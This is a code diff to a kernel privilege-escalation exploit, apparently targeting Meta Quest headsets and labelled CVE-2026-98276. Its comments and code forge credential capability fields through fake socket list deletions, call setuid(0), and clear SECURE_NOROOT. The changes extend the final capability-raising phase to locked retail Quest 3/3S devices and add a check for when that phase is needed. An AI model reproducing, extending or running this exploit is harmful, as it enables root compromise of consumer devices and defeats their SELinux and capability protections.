@@ -14,7 +14,7 @@
  *   Phase 2: the same fake-sock writes set cred->cap_effective and cap_permitted to
  *            controlled pointer values (granting CAP_SETGID/CAP_SETUID etc.); the
  *            loop then calls setgid(0)/setuid(0) and becomes uid 0.
- *   Phase 3 (4.19 Quest 2 / Quest Pro only): a second fake-sock hit raises
+ *   Phase 3 (restricted-cap Q2/QPro and locked-retail Q3/3S): a second fake-sock hit raises
  *            cred->cap_bset and cred->cap_inheritable to writable pointer values whose
  *            address bits form the capability mask.  A root exec derives its
  *            permitted/effective sets from cap_bset|cap_inheritable, so the root child
@@ -2091,7 +2091,7 @@ static void build_fake_page(void)
 		tp64(t, g_t.sock_skc_node + 8, selinux + g_t.selinux_enforcing);
 	} else if (g_phase == 3) {
 		/*
-		 * Phase 3: raise cap_bset and clear Q2's locked SECURE_NOROOT.
+		 * Phase 3: raise cap_bset and clear locked SECURE_NOROOT.
 		 * Each hlist deletion stores next into *pprev and writes pprev
 		 * into next->pprev (i.e. next+8).  The skc_node deletion writes
 		 * a writable pointer into cap_bset.  The portaddr deletion writes
@@ -2567,7 +2567,7 @@ static uint64_t perf_cred_leak(uid_t target_uid)
 }
 
 /* ------------------------------------------------------------------ */
-/* 4.19 Q2 / Quest Pro Phase 3: raise cap_bset + cap_inheritable        */
+/* Phase 3: raise cap_bset + cap_inheritable when CapBnd is restricted   */
 /* ------------------------------------------------------------------ */
 
 /*
@@ -2664,6 +2664,17 @@ static uint64_t cap_critical_mask(void)
 	for (i = 0; i < sizeof(critical); i++)
 		m |= 1ULL << critical[i];
 	return m;
+}
+
+static int cap_bset_needs_raise(void)
+{
+	uint64_t bnd = 0, inh = 0;
+
+	if (read_cap_status(&bnd, &inh) != 0)
+		return 1;
+	if ((bnd & cap_critical_mask()) != cap_critical_mask())
+		return 1;
+	return prctl(PR_GET_SECUREBITS, 0, 0, 0, 0) != 0;
 }
 
 static void print_cap_mask_missing(uint64_t u)
@@ -3290,8 +3301,9 @@ static int root_payload(void)
 	/*
 	 * The forged credential's bitmasks are pointer values, so the main thread
 	 * may lack CAP_FOWNER/DAC_OVERRIDE.  A shell exec'd while uid==0 derives
-	 * its permitted/effective sets from cap_bset|cap_inheritable: Phase 3 raises
-	 * those for Q2/Quest Pro, and Quest 3/3S already have a full bounding set.
+	 * its permitted/effective sets from cap_bset|cap_inheritable: Phase 3
+	 * raises those whenever the current shell bounding set is restricted,
+	 * including Q2/Quest Pro and locked-retail Quest 3/3S devices.
 	 */
 	snprintf(cmd, sizeof(cmd),
 		 "printf 'uid=0 euid=0 -- CVE-2026-98276 Macaron\\n' > %s && "
@@ -4010,7 +4022,7 @@ int main(int argc, char **argv)
 				       "%.2fs)\n", i + 1,
 				       i + 1 - phase2_start,
 				       (double)ticks_ns(rd_cnt() - t0) / 1e9);
-				if (g_t.feature_cap_bset_raise) {
+				if (g_t.feature_cap_bset_raise && cap_bset_needs_raise()) {
 					if (setup_cap_raise_phase3() == 0) {
 						phase3_start = i + 1;
 						continue;
